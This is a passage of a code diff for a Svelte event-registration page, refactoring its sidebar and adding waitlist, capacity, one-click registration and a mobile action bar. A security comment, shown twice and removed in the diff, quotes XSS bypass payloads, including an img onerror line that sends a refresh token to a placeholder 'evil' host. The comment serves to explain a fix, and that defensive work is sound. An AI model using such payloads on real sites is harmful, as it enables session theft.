+						<p>You have organizer access for this event.</p>
+						{#if (viewerStatus?.pendingApprovalCount ?? 0) > 0}
+							<a
+								href="/events/{eventId}/attendees"
+								class="mt-1 inline-flex items-center gap-1 rounded-full px-2.5 py-0.5 text-[11px] font-semibold no-underline hover:opacity-90"
+								style="background-color: {themeColor.smallCover}; color: {themeColor.text};"
+							>
+								<span class="size-1.5 rounded-full bg-amber-500"></span>
+								{viewerStatus?.pendingApprovalCount} pending approval
+							</a>
+						{/if}
 					</div>
 					<button
-						class="flex items-center justify-center gap-1 rounded-full px-3.5 py-2 text-sm font-medium transition-colors"
+						class="flex shrink-0 items-center justify-center gap-1 rounded-full px-3.5 py-2 text-sm font-medium transition-colors"
 						style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
 						on:click={() => goto(`/events/${eventId}`)}
 					>
@@ -570,165 +863,25 @@
 
 			<!-- Desktop Only Sections -->
 			<div class="hidden md:block {isEventOrganizer ? '' : 'mt-4'}">
-				<!-- Presented By -->
-				{#if collectionInfo}
-				<div class="rounded-2xl p-4" style="background-color: {themeColor.cover};">
-					<div class="flex items-center justify-between gap-3">
-						<div class="flex gap-3">
-							<img src={collectionInfo.profilePictureUrl || '/tech-icon.svg'} alt="" class="size-9 rounded-[9px] object-cover" style="background-color: {themeColor.smallCover};" on:error={(e) => { (e.currentTarget as HTMLImageElement).src = '/tech-icon.svg'; }} />
-							<div>
-								<p class="text-xs" style="color: {themeColor.lightText};">Presented by</p>
-								<a href={collectionInfo.slug ? `/c/${collectionInfo.slug}` : `/collection/${collectionInfo._id}/events`} class="flex items-center gap-1 text-sm font-medium no-underline hover:underline" style="color: {themeColor.text};">
-									{collectionInfo.name}
-									<svg width="8" height="8" viewBox="0 0 8 8" fill="none"><path d="M3 1l3 3-3 3" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
-								</a>
-							</div>
-						</div>
-						<button
-							class="rounded-full px-3.5 py-2 text-sm font-normal transition-colors disabled:opacity-60"
-							style="background-color: {themeColor.smallCover}; color: {themeColor.text};"
-							disabled={eventSubscribing}
-							on:click={handleEventSubscribeClick}
-						>
-							{eventSubscribing ? '...' : 'Subscribe'}
-						</button>
-					</div>
-					{#if event.description}
-					<p class="mt-3 line-clamp-3 text-sm font-light leading-6" style="color: {themeColor.lightText};">
-						<!--
-							C-14 — `{@html}` REMOVED. This was
-							`{@html event.description.replace(/<[^>]*>/g, '').slice(0, 150)}`.
-
-							A regex tag-strip is not a sanitiser, and re-parsing its output
-							with `{@html}` defeats whatever it did do. Two one-line bypasses:
-
-							  nested tag        `<<a>img src=x onerror=…>`
-							                    the regex eats `<a>`, leaving a live `<img>`
-
-							  unterminated tag  `<img src=x onerror=fetch('//evil/'+localStorage.auth_refresh_token)`
-							                    no `>` anywhere, so the regex matches nothing
-							                    and the parser auto-closes it on insertion
-
-							This sink is inside the *Presented by* card, so it fires on any
-							event belonging to a collection. The `.replace()` read as though
-							the value were already sanitised, which is why it survived a
-							review that fixed the other sink on this page.
-
-							This only ever wanted plain text — so let Svelte escape it. The
-							regex stays as a display nicety (strip markup from the preview),
-							not as a security control.
-						-->
-						{stripTagsForPreview(event.description)}
-					</p>
-					{/if}
-				</div>
-				{/if}
-
-				{#if linkedCommunities.length > 0}
-					<div class="mt-3 space-y-2">
-						{#each linkedCommunities as comm (comm._id)}
-							<a
-								href={`/communities/${comm.slug || comm._id}`}
-								class="flex items-center justify-between gap-3 rounded-2xl p-3.5 no-underline transition hover:opacity-95"
-								style="background-color: {themeColor.cover}; border: 1px solid {themeColor.toggle};"
-							>
-								<div class="flex min-w-0 items-center gap-3">
-									{#if comm.avatarUrl}
-										<img src={comm.avatarUrl} alt={comm.name} class="size-9 shrink-0 rounded-xl object-cover" />
-									{:else}
-										<div class="flex size-9 shrink-0 items-center justify-center rounded-xl text-sm font-bold" style="background-color: {themeColor.button}; color: {themeColor.buttonText};">
-											{comm.name.charAt(0).toUpperCase()}
-										</div>
-									{/if}
-									<div class="min-w-0">
-										<p class="text-[11px]" style="color: {themeColor.lightText};">Part of Community</p>
-										<p class="truncate text-sm font-semibold" style="color: {themeColor.text};">{comm.name}</p>
-									</div>
-								</div>
-								<span class="shrink-0 rounded-full px-3 py-1 text-xs font-medium" style="background-color: {themeColor.smallCover}; color: {themeColor.text};">
-									Explore →
-								</span>
-							</a>
-						{/each}
-					</div>
-				{/if}
-
-				<!-- GAP 9 — promoter CTA. Renders nothing at all when the organizer
-				     hasn't enabled promoter mode, so the column is unchanged for
-				     every event that doesn't use it. -->
-				<PromoterCard
+				<EventSidebarMeta
+					{event}
 					{eventId}
-					eventTitle={event?.title ?? ''}
-					eventSlug={event?.customLinkSlug ?? ''}
+					{collectionInfo}
+					{linkedCommunities}
+					{features}
+					{organizerProfile}
+					{organizers}
+					{organizerEmail}
+					{showAttendingSection}
+					{showAttendeeCount}
+					{showAttendeeNames}
+					{attendeeCount}
+					{attendingNames}
+					{remainingCount}
 					{themeColor}
-					promoter={features?.promoter ?? null}
+					{eventSubscribing}
+					onSubscribeClick={handleEventSubscribeClick}
 				/>
-
-				<!-- Organized By -->
-				<div class="mt-6 rounded-[16px] p-4" style="background-color: {themeColor.cover};">
-					<h3 class="mb-4 border-b pb-2 text-sm font-normal" style="color: {themeColor.lightText}; border-color: {themeColor.toggle};">
-						Organized By
-					</h3>
-					<div class="space-y-3">
-						<!-- Main organizer -->
-						<OrganiserList
-							organizerName={event.eventOrganizerName ?? 'Organizer'}
-							organizerAvatar={organizerProfile?.profilePictureUrl || '/john-avatar.svg'}
-							organizerSocial={!!organizerProfile?.socialLinks && Object.values(organizerProfile.socialLinks).some(Boolean)}
-							socialLinks={organizerProfile?.socialLinks ?? {}}
-							iconColor={themeColor.text}
-							iconBgColor={themeColor.cover}
-						/>
-						<!-- Co-organizers from admins (only those with a name or email) -->
-						{#each organizers.filter((a) => a.displayName || a.email) as admin}
-							<OrganiserList
-								organizerName={admin.displayName ?? admin.email ?? 'Co-organizer'}
-								organizerAvatar="/user1-icon.svg"
-								organizerSocial={false}
-								iconColor={themeColor.text}
-								iconBgColor={themeColor.cover}
-							/>
-						{/each}
-					</div>
-
-					<!-- Attending (organizer-controlled: count / names) -->
-					{#if showAttendingSection}
-					<div class="mt-6">
-						<h3 class="mb-4 border-b pb-2 text-sm font-normal" style="color: {themeColor.lightText}; border-color: {themeColor.toggle};">
-							{#if showAttendeeCount}{attendeeCount} Attending{:else}Attending{/if}
-						</h3>
-						{#if showAttendeeCount && attendeeCount === 0}
-						<p class="text-sm" style="color: {themeColor.lightText};">Be the first to register</p>
-						{:else if showAttendeeNames}
-						<div class="space-y-2">
-							<p class="max-w-[334px] text-sm" style="color: {themeColor.lightText};">
-								{attendingNames}{#if showAttendeeCount && remainingCount > 0} and {remainingCount} others{/if}
-							</p>
-						</div>
-						{/if}
-					</div>
-					{/if}
-
-					<!-- Footer Links -->
-					<div class="mt-6 flex flex-col space-y-2">
-						<a href="mailto:{organizerEmail || 'info@rondwell.com'}" class="text-sm font-normal" style="color: {themeColor.lightText};">Contact the Organizer</a>
-						<a href="mailto:info@rondwell.com?subject=Report Event: {event.title}" class="text-sm font-normal" style="color: {themeColor.lightText};">Report Event</a>
-					</div>
-					{#if event.category}
-					<div class="mt-4 w-fit rounded-full border px-3 py-1.5 text-sm" style="border-color: {themeColor.toggle}; color: {themeColor.lightText};">
-						<span class="mr-1">#</span>{event.category}
-					</div>
-					{/if}
-					{#if event.tags?.length}
-					<div class="mt-3 flex flex-wrap gap-2">
-						{#each event.tags as tag}
-						<div class="w-fit rounded-full border px-2 py-1 text-xs" style="border-color: {themeColor.toggle}; color: {themeColor.lightText};">
-							<span class="mr-1">#</span>{tag}
-						</div>
-						{/each}
-					</div>
-					{/if}
-				</div>
 			</div>
 		</div>
 
@@ -736,9 +889,41 @@
 		<div class="flex-1">
 			<!-- Event Title Card -->
 			<div class="mb-5 rounded-[16px] p-5" style="background-color: {themeColor.cover};">
-				<h2 class="text-3xl font-bold md:text-[48px] md:leading-[56px]" style="color: {themeColor.text};">
+				<div class="mb-2 flex items-center justify-between gap-3">
+					<div class="flex flex-wrap items-center gap-2">
+						{#if eventStatusPill}
+							<span
+								class="inline-flex items-center gap-1.5 rounded-full px-3 py-1 text-xs font-semibold"
+								style={eventStatusPill.kind === 'live'
+									? 'background-color: rgba(239, 68, 68, 0.14); color: #ef4444;'
+									: eventStatusPill.kind === 'soon'
+										? `background-color: ${themeColor.smallCover}; color: ${themeColor.text};`
+										: `background-color: ${themeColor.smallCover}; color: ${themeColor.lightText};`}
+							>
+								{#if eventStatusPill.kind === 'live'}
+									<span class="relative flex size-2">
+										<span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-red-400 opacity-75"></span>
+										<span class="relative inline-flex size-2 rounded-full bg-red-500"></span>
+									</span>
+								{/if}
+								{eventStatusPill.label}
+							</span>
+						{/if}
+					</div>
+					<button
+						type="button"
+						class="inline-flex items-center gap-1.5 rounded-full border px-3 py-1.5 text-xs font-medium transition-opacity hover:opacity-80"
+						style="border-color: {themeColor.toggle}; background-color: {themeColor.smallCover}; color: {themeColor.text};"
+						on:click={handleShareEvent}
+						aria-label="Share event"
+					>
+						<Icon icon="mdi:share-variant-outline" class="text-sm" />
+						Share
+					</button>
+				</div>
+				<h1 class="text-3xl font-bold md:text-[48px] md:leading-[56px]" style="color: {themeColor.text};">
 					{event.title}
-				</h2>
+				</h1>
 
 				<!-- GAP 7 — age badge. Themed, never hardcoded colours. -->
 				{#if features?.ageRestriction?.enabled}
@@ -792,15 +977,15 @@
 							style="background-color: {themeColor.smallCover}; color: {themeColor.text};"
 						>
 							<div class="flex h-[36px] w-[32px] flex-col rounded border" style="border-color: {themeColor.toggle};">
-								<p class="py-[1px] text-center text-[9px]" style="background-color: {themeColor.cover}; color: {themeColor.lightText};">{new Date(dayData.date).toLocaleDateString('en-US', { month: 'short' })}</p>
+								<p class="py-[1px] text-center text-[9px]" style="background-color: {themeColor.cover}; color: {themeColor.lightText};">{formatDateInZone(dayData.date, eventZone, { month: 'short' })}</p>
 								<div class="flex flex-1 items-center justify-center">
-									<p class="text-xs font-medium">{new Date(dayData.date).getDate()}</p>
+									<p class="text-xs font-medium">{formatDateInZone(dayData.date, eventZone, { day: 'numeric' })}</p>
 								</div>
 							</div>
 							<div>
 								<div class="text-xs font-medium">{dayData.label || `Day ${dayData.dayNumber}`}</div>
 								<div class="text-[10px]" style="color: {themeColor.lightText};">
-									{new Date(dayData.startTime).toLocaleTimeString('en-US', { hour: 'numeric', minute: '2-digit' })} – {new Date(dayData.endTime).toLocaleTimeString('en-US', { hour: 'numeric', minute: '2-digit' })}
+									{formatInZone(dayData.startTime, eventZone, { hour: 'numeric', minute: '2-digit', hour12: true })} – {formatInZone(dayData.endTime, eventZone, { hour: 'numeric', minute: '2-digit', hour12: true })}
 								</div>
 							</div>
 						</div>
@@ -907,12 +1092,25 @@
 			</div>
 
 			<!-- Registration Section -->
-			<div class="mb-5 flex flex-col rounded-2xl border" style="border-color: {themeColor.toggle}; background-color: {themeColor.cover};">
+			<div bind:this={registrationCardEl} class="mb-5 flex flex-col rounded-2xl border" style="border-color: {themeColor.toggle}; background-color: {themeColor.cover};">
 				<h2 class="rounded-t-2xl px-5 py-2 text-lg font-normal" style="background-color: {themeColor.smallCover}; color: {themeColor.text};">
 					Registration
 				</h2>
 
-				{#if event.eventStatus === 'ENDED' || event.eventStatus === 'CANCELLED' || (event.endDateTime && new Date(event.endDateTime) < new Date())}
+				{#if hasActiveRegistrationState && viewerStatus && !showRegisterAnother}
+					<AttendeeStatusCard
+						{viewerStatus}
+						{event}
+						{eventId}
+						eventSlug={event?.customLinkSlug ?? ''}
+						{themeColor}
+						{organizerEmail}
+						onResumePayment={handleResumePayment}
+						onRefresh={refreshAfterRegistration}
+						onRegisterAnother={() => (showRegisterAnother = true)}
+					/>
+
+				{:else if isEventEndedOrCancelled}
 				<div class="flex flex-col px-5 py-5">
 					<div class="flex items-center gap-3">
 						<img src="/reg-closed.svg" alt="" class="h-[42px] w-[42px]" />
@@ -934,14 +1132,83 @@
 					</a>
 				</div>
 
-				{:else if !event.registrationOpen}
+				{:else if waitlistEligible}
+				<div class="flex flex-col px-5 py-5">
+					{#if waitlistJoinedEntry}
+						<div class="rounded-xl border p-4" style="background-color: {themeColor.bg}; border-color: {themeColor.toggle};">
+							<h3 class="text-base font-semibold" style="color: {themeColor.text};">You're on the Waitlist!</h3>
+							<p class="mt-1 text-xs" style="color: {themeColor.lightText};">
+								{#if waitlistJoinedEntry.position}
+									You're #{waitlistJoinedEntry.position} in line.
+								{/if}
+								We'll email you if a spot opens up.
+							</p>
+						</div>
+					{:else}
+						<div class="flex items-center gap-3">
+							<div class="flex size-10 items-center justify-center rounded-full" style="background-color: {themeColor.smallCover}; color: {themeColor.text};">
+								<Icon icon="mdi:format-list-bulleted" class="text-xl" />
+							</div>
+							<div>
+								<h3 class="text-lg font-semibold" style="color: {themeColor.text};">
+									{isEventAtCapacity || !anyTicketAvailable ? 'Join the Waitlist' : 'Registration Closed · Waitlist Open'}
+								</h3>
+								<p class="text-xs" style="color: {themeColor.lightText};">
+									{isEventAtCapacity || !anyTicketAvailable
+										? 'Tickets are currently full. Join the waitlist to be notified when spots open.'
+										: 'Add your details to join the waitlist for this event.'}
+								</p>
+							</div>
+						</div>
+						<form class="mt-4 space-y-3" on:submit|preventDefault={handleWaitlistSubmit}>
+							<div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+								<input
+									bind:value={waitlistFirstName}
+									placeholder="First name *"
+									required
+									class="w-full rounded-lg border px-3 py-2.5 text-sm focus:outline-none"
+									style="background-color: {themeColor.bg}; border-color: {themeColor.toggle}; color: {themeColor.text};"
+								/>
+								<input
+									bind:value={waitlistLastName}
+									placeholder="Last name"
+									class="w-full rounded-lg border px-3 py-2.5 text-sm focus:outline-none"
+									style="background-color: {themeColor.bg}; border-color: {themeColor.toggle}; color: {themeColor.text};"
+								/>
+							</div>
+							<input
+								bind:value={waitlistEmail}
+								type="email"
+								placeholder="Email address *"
+								required
+								class="w-full rounded-lg border px-3 py-2.5 text-sm focus:outline-none"
+								style="background-color: {themeColor.bg}; border-color: {themeColor.toggle}; color: {themeColor.text};"
+							/>
+							{#if waitlistError}
+								<p class="text-xs text-red-500">{waitlistError}</p>
+							{/if}
+							<button
+								type="submit"
+								disabled={waitlistSubmitting}
+								class="w-full rounded-lg px-4 py-2.5 text-sm font-medium transition-opacity hover:opacity-90 disabled:opacity-50"
+								style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+							>
+								{waitlistSubmitting ? 'Joining Waitlist...' : 'Join Waitlist'}
+							</button>
+						</form>
+					{/if}
+				</div>
+
+				{:else if !event.registrationOpen || isRegistrationDeadlinePassed}
 				<div class="flex flex-col px-5 py-5">
 					<div class="flex items-center gap-3">
 						<img src="/reg-closed.svg" alt="" class="h-[42px] w-[42px]" />
 						<h3 class="text-xl font-semibold" style="color: {themeColor.text};">Registration Closed</h3>
 					</div>
 					<p class="mt-3 text-sm leading-relaxed" style="color: {themeColor.lightText};">
-						This event is currently not taking registrations. You may contact the host or subscribe to receive updates.
+						{isRegistrationDeadlinePassed
+							? 'The registration deadline for this event has passed.'
+							: 'This event is currently not taking registrations. You may contact the host or subscribe to receive updates.'}
 					</p>
 					<a
 						href="mailto:{organizerEmail || 'info@rondwell.com'}"
@@ -951,7 +1218,57 @@
 						Contact Organizer
 					</a>
 				</div>
+
+				{:else if isEventAtCapacity}
+				<div class="flex flex-col px-5 py-5">
+					<div class="flex items-center gap-3">
+						<img src="/reg-closed.svg" alt="" class="h-[42px] w-[42px]" />
+						<h3 class="text-xl font-semibold" style="color: {themeColor.text};">Event at Full Capacity</h3>
+					</div>
+					<p class="mt-3 text-sm leading-relaxed" style="color: {themeColor.lightText};">
+						All available spots for this event have been claimed.
+					</p>
+					<a
+						href="mailto:{organizerEmail || 'info@rondwell.com'}"
+						class="mt-4 inline-flex items-center justify-center self-start rounded-lg px-16 py-3 text-sm font-medium transition-opacity hover:opacity-90"
+						style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+					>
+						Contact Organizer
+					</a>
+				</div>
+
 				{:else}
+				{#if showRegisterAnother && hasActiveRegistrationState}
+					<div class="flex items-center justify-between border-b px-5 py-2.5 text-xs" style="border-color: {themeColor.toggle};">
+						<button
+							class="font-medium hover:underline"
+							style="color: {themeColor.text};"
+							on:click={() => (showRegisterAnother = false)}
+						>
+							← Back to your registration status
+						</button>
+					</div>
+				{/if}
+				{#if hasParticipantBanner && !hasActiveRegistrationState && viewerStatus}
+					<div
+						class="mx-5 mt-4 flex flex-wrap items-center justify-between gap-2 rounded-xl border px-3.5 py-2.5 text-xs"
+						style="background-color: {themeColor.smallCover}; border-color: {themeColor.toggle}; color: {themeColor.text};"
+					>
+						<span>
+							Recognized as <strong>{viewerStatus.participantRole}</strong>
+							{#if viewerStatus.participantStatus}
+								({viewerStatus.participantStatus.replace(/_/g, ' ')})
+							{/if}
+						</span>
+						<button
+							class="rounded-md px-2.5 py-1 font-medium"
+							style="background-color: {themeColor.cover}; color: {themeColor.text}; border: 1px solid {themeColor.toggle};"
+							on:click={() => goto(event?.customLinkSlug ? `/e/${event.customLinkSlug}/participant` : `/event-page/${eventId}/participant`)}
+						>
+							Open Portal
+						</button>
+					</div>
+				{/if}
 				{#if isFreeNoTicketEvent}
 				<p class="my-4 px-5 text-base" style="color: {themeColor.text};">
 					Welcome! Register below to attend this event.
@@ -965,8 +1282,9 @@
 				<div class="mb-5 flex flex-col gap-3 px-5">
 					{#each ticketTypes as ticket (ticket._id)}
 					{@const available = isTicketAvailable(ticket)}
-					{@const salesEnded = getTicketSalesEndLabel(ticket)}
+					{@const salesLabel = getTicketSalesStatusLabel(ticket)}
 					{@const remaining = getTicketRemaining(ticket)}
+					{@const maxQty = getTicketMaxQty(ticket)}
 					<button
 						class="relative block w-full text-left rounded-lg border-2 p-4 transition-colors {available ? 'cursor-pointer' : 'cursor-not-allowed opacity-60'}"
 						style="background-color: {themeColor.bg}; border-color: {selectedTicket === ticket._id ? themeColor.button : themeColor.toggle};"
@@ -1009,8 +1327,8 @@
 						{#if ticket.description}
 						<div class="ticket-desc mt-2 text-xs leading-relaxed" style="color: {themeColor.lightText};">{@html sanitizeHtml(ticket.description)}</div>
 						{/if}
-						{#if salesEnded}
-						<p class="mt-2 text-xs" style="color: {themeColor.lightText};">{salesEnded}</p>
+						{#if salesLabel}
+						<p class="mt-2 text-xs" style="color: {themeColor.lightText};">{salesLabel}</p>
 						{/if}
 
 						<!-- Group Registration Quantity Selector -->
@@ -1039,10 +1357,9 @@
 									style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
 									on:click|stopPropagation={() => {
 										const current = ticketQuantity[ticket._id] ?? 1;
-										const max = Math.min(maxGroupSize, ticket.quantityAvailable ?? maxGroupSize);
-										if (current < max) { ticketQuantity[ticket._id] = current + 1; ticketQuantity = ticketQuantity; }
+										if (current < maxQty) { ticketQuantity[ticket._id] = current + 1; ticketQuantity = ticketQuantity; }
 									}}
-									disabled={(ticketQuantity[ticket._id] ?? 1) >= Math.min(maxGroupSize, ticket.quantityAvailable ?? maxGroupSize)}
+									disabled={(ticketQuantity[ticket._id] ?? 1) >= maxQty}
 									aria-label="Increase quantity"
 								>
 									<svg width="14" height="14" viewBox="0 0 24 24" fill="none"><path d="M12 5v14M5 12h14" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
@@ -1076,33 +1393,55 @@
 
 				<!-- Register Button -->
 				<div class="px-5 pb-5">
-					<button
-						class="w-full cursor-pointer rounded-lg px-4 py-2.5 text-base font-medium transition-colors disabled:opacity-50 disabled:cursor-not-allowed"
-						style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
-						on:click={() => (showAddModal = true)}
-						disabled={!isFreeNoTicketEvent && (!selectedTicket || ticketTypes.length === 0 || !anyTicketAvailable || !selectedTicketAvailable)}
-					>
-						{#if !anyTicketAvailable && !isFreeNoTicketEvent}
-							Tickets Unavailable
-						{:else if isFreeNoTicketEvent}
-							Register
-						{:else}
-							{getRegisterButtonLabel()}
-						{/if}
-					</button>
-					<RegistrationModal
-						bind:open={showAddModal}
-						eventData={event}
-						selectedTicketId={selectedTicket}
-						{ticketTypes}
-						{registrationFields}
-						ticketQuantity={ticketQuantity[selectedTicket] ?? 1}
-						isGroupRegistration={isGroupEnabled && (ticketQuantity[selectedTicket] ?? 1) > 1}
-						{features}
-					/>
+					{#if canOneClickRegister}
+						<button
+							class="w-full cursor-pointer rounded-lg px-4 py-2.5 text-base font-medium transition-colors disabled:opacity-50 disabled:cursor-not-allowed"
+							style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+							on:click={handleOneClickRegister}
+							disabled={oneClickSubmitting || (!isFreeNoTicketEvent && (!selectedTicket || !anyTicketAvailable || !selectedTicketAvailable))}
+						>
+							{oneClickSubmitting ? 'Registering...' : getRegisterButtonLabel()}
+						</button>
+						<button
+							type="button"
+							class="mt-2 w-full text-center text-xs underline-offset-2 hover:underline"
+							style="color: {themeColor.lightText};"
+							on:click={() => (showAddModal = true)}
+						>
+							Register with custom details
+						</button>
+					{:else}
+						<button
+							class="w-full cursor-pointer rounded-lg px-4 py-2.5 text-base font-medium transition-colors disabled:opacity-50 disabled:cursor-not-allowed"
+							style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+							on:click={() => (showAddModal = true)}
+							disabled={!isFreeNoTicketEvent && (!selectedTicket || ticketTypes.length === 0 || !anyTicketAvailable || !selectedTicketAvailable)}
+						>
+							{#if !anyTicketAvailable && !isFreeNoTicketEvent}
+								Tickets Unavailable
+							{:else if isFreeNoTicketEvent}
+								Register
+							{:else}
+								{getRegisterButtonLabel()}
+							{/if}
+						</button>
+					{/if}
 				</div>
 				{/if}
 			</div>
+
+			<RegistrationModal
+				bind:open={showAddModal}
+				eventData={event}
+				selectedTicketId={selectedTicket}
+				{ticketTypes}
+				{registrationFields}
+				ticketQuantity={ticketQuantity[selectedTicket] ?? 1}
+				isGroupRegistration={isGroupEnabled && (ticketQuantity[selectedTicket] ?? 1) > 1}
+				{features}
+				resumeRegistration={resumeRegistrationPayload}
+				onRegistrationSuccess={refreshAfterRegistration}
+			/>
 
 			<!-- About Event -->
 			{#if event.description}
@@ -1222,121 +1561,122 @@
 			</div>
 			{/if}
 
-			<!-- Mobile: Organized By -->
+			<!-- Mobile: Sidebar Meta (includes collection, linked communities, promoter, organizer & tags) -->
 			<div class="md:hidden">
-				{#if collectionInfo}
-				<div class="mb-4 rounded-2xl p-4" style="background-color: {themeColor.cover};">
-					<div class="flex items-center justify-between gap-3">
-						<div class="flex gap-3">
-							<img src={collectionInfo.profilePictureUrl || '/tech-icon.svg'} alt="" class="size-9 rounded-[9px] object-cover" style="background-color: {themeColor.smallCover};" on:error={(e) => { (e.currentTarget as HTMLImageElement).src = '/tech-icon.svg'; }} />
-							<div>
-								<p class="text-xs" style="color: {themeColor.lightText};">Presented by</p>
-								<a href={collectionInfo.slug ? `/c/${collectionInfo.slug}` : `/collection/${collectionInfo._id}/events`} class="flex items-center gap-1 text-sm font-medium no-underline hover:underline" style="color: {themeColor.text};">
-									{collectionInfo.name}
-									<svg width="8" height="8" viewBox="0 0 8 8" fill="none"><path d="M3 1l3 3-3 3" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
-								</a>
-							</div>
-						</div>
-						<button
-							class="rounded-full px-3.5 py-2 text-sm font-normal transition-colors disabled:opacity-60"
-							style="background-color: {themeColor.smallCover}; color: {themeColor.text};"
-							disabled={eventSubscribing}
-							on:click={handleEventSubscribeClick}
-						>
-							{eventSubscribing ? '...' : 'Subscribe'}
-						</button>
-					</div>
-					{#if event.description}
-					<p class="mt-3 line-clamp-3 text-sm font-light leading-6" style="color: {themeColor.lightText};">
-						<!--
-							C-14 — `{@html}` REMOVED. This was
-							`{@html event.description.replace(/<[^>]*>/g, '').slice(0, 150)}`.
-
-							A regex tag-strip is not a sanitiser, and re-parsing its output
-							with `{@html}` defeats whatever it did do. Two one-line bypasses:
-
-							  nested tag        `<<a>img src=x onerror=…>`
-							                    the regex eats `<a>`, leaving a live `<img>`
-
-							  unterminated tag  `<img src=x onerror=fetch('//evil/'+localStorage.auth_refresh_token)`
-							                    no `>` anywhere, so the regex matches nothing
-							                    and the parser auto-closes it on insertion
-
-							This sink is inside the *Presented by* card, so it fires on any
-							event belonging to a collection. The `.replace()` read as though
-							the value were already sanitised, which is why it survived a
-							review that fixed the other sink on this page.
-
-							This only ever wanted plain text — so let Svelte escape it. The
-							regex stays as a display nicety (strip markup from the preview),
-							not as a security control.
-						-->
-						{stripTagsForPreview(event.description)}
-					</p>
-					{/if}
-				</div>
-				{/if}
-
-				<div class="rounded-[16px] p-4" style="background-color: {themeColor.cover};">
-					<h3 class="mb-4 border-b pb-2 text-sm font-normal" style="color: {themeColor.lightText}; border-color: {themeColor.toggle};">
-						Organized By
-					</h3>
-					<div class="space-y-3">
-						<OrganiserList
-							organizerName={event.eventOrganizerName ?? 'Organizer'}
-							organizerAvatar={organizerProfile?.profilePictureUrl || '/john-avatar.svg'}
-							organizerSocial={!!organizerProfile?.socialLinks && Object.values(organizerProfile.socialLinks).some(Boolean)}
-							socialLinks={organizerProfile?.socialLinks ?? {}}
-							iconColor={themeColor.text}
-							iconBgColor={themeColor.cover}
-						/>
-						{#each organizers.filter((a) => a.displayName || a.email) as admin}
-							<OrganiserList
-								organizerName={admin.displayName ?? admin.email ?? 'Co-organizer'}
-								organizerAvatar="/user1-icon.svg"
-								organizerSocial={false}
-								iconColor={themeColor.text}
-								iconBgColor={themeColor.cover}
-							/>
-						{/each}
-					</div>
-					{#if showAttendingSection}
-					<div class="mt-6">
-						<h3 class="mb-4 border-b pb-2 text-sm font-normal" style="color: {themeColor.lightText}; border-color: {themeColor.toggle};">
-							{#if showAttendeeCount}{attendeeCount} Attending{:else}Attending{/if}
-						</h3>
-						{#if showAttendeeCount && attendeeCount === 0}
-						<p class="text-sm" style="color: {themeColor.lightText};">Be the first to register</p>
-						{:else if showAttendeeNames}
-						<p class="max-w-[334px] text-sm" style="color: {themeColor.lightText};">
-							{attendingNames}{#if showAttendeeCount && remainingCount > 0} and {remainingCount} others{/if}
-						</p>
-						{/if}
-					</div>
-					{/if}
-					<div class="mt-6 flex flex-col space-y-2 mb-4">
-						<a href="mailto:{organizerEmail || 'info@rondwell.com'}" class="text-sm" style="color: {themeColor.lightText};">Contact the Organizer</a>
-						<a href="mailto:info@rondwell.com?subject=Report Event: {event.title}" class="text-sm" style="color: {themeColor.lightText};">Report Event</a>
-					</div>
-					{#if event.category}
-					<div class="mb-3 w-fit rounded-full border px-3 py-1.5 text-sm" style="border-color: {themeColor.toggle}; color: {themeColor.lightText};">
-						<span class="mr-1">#</span>{event.category}
-					</div>
-					{/if}
-					{#if event.tags?.length}
-					<div class="flex flex-wrap gap-2">
-						{#each event.tags as tag}
-						<div class="w-fit rounded-full border px-2 py-1 text-xs" style="border-color: {themeColor.toggle}; color: {themeColor.lightText};">
-							<span class="mr-1">#</span>{tag}
-						</div>
-						{/each}
-					</div>
-					{/if}
-				</div>
+				<EventSidebarMeta
+					{event}
+					{eventId}
+					{collectionInfo}
+					{linkedCommunities}
+					{features}
+					{organizerProfile}
+					{organizers}
+					{organizerEmail}
+					{showAttendingSection}
+					{showAttendeeCount}
+					{showAttendeeNames}
+					{attendeeCount}
+					{attendingNames}
+					{remainingCount}
+					{themeColor}
+					{eventSubscribing}
+					onSubscribeClick={handleEventSubscribeClick}
+				/>
 			</div>
 		</div>
 	</div>
 </div>
+
+<!-- Sticky Mobile Action Bar (above floating bottom nav, hidden while registration card is visible or modal is open) -->
+{#if !registrationCardVisible && !showAddModal}
+	<div
+		class="md:hidden fixed left-3 right-3 z-40 flex items-center justify-between gap-3 rounded-2xl border px-4 py-3 shadow-lg backdrop-blur-md"
+		style="bottom: calc(env(safe-area-inset-bottom) + 82px); background-color: {themeColor.cover}; border-color: {themeColor.toggle};"
+	>
+		<div class="min-w-0">
+			{#if hasActiveRegistrationState && viewerStatus?.status === 'ATTENDING'}
+				<p class="text-xs font-semibold" style="color: {themeColor.text};">You're Going!</p>
+				<p class="truncate text-[11px]" style="color: {themeColor.lightText};">
+					{viewerStatus.ticketTypeName ?? 'Confirmed Ticket'}
+				</p>
+			{:else if hasActiveRegistrationState && viewerStatus?.status === 'CHECKED_IN'}
+				<p class="text-xs font-semibold" style="color: {themeColor.text};">Checked In</p>
+				<p class="truncate text-[11px]" style="color: {themeColor.lightText};">Welcome to the event</p>
+			{:else if hasActiveRegistrationState && viewerStatus?.status === 'UNAPPROVED'}
+				<p class="text-xs font-semibold" style="color: {themeColor.text};">Approval Pending</p>
+				<p class="truncate text-[11px]" style="color: {themeColor.lightText};">Awaiting host review</p>
+			{:else if hasActiveRegistrationState && viewerStatus?.status === 'PENDING'}
+				<p class="text-xs font-semibold" style="color: {themeColor.text};">Payment Incomplete</p>
+				<p class="truncate text-[11px]" style="color: {themeColor.lightText};">Finish checkout</p>
+			{:else}
+				<p class="truncate text-xs font-semibold" style="color: {themeColor.text};">{event.title}</p>
+				<p class="text-[11px]" style="color: {themeColor.lightText};">{getStickyPriceLabel()}</p>
+			{/if}
+		</div>
+
+		{#if hasActiveRegistrationState && (viewerStatus?.status === 'ATTENDING' || viewerStatus?.status === 'CHECKED_IN')}
+			<button
+				type="button"
+				class="shrink-0 rounded-xl px-4 py-2 text-xs font-semibold"
+				style="background-color: {themeColor.button}; color: {themeColor.buttonText};"
+				on:click={() => {
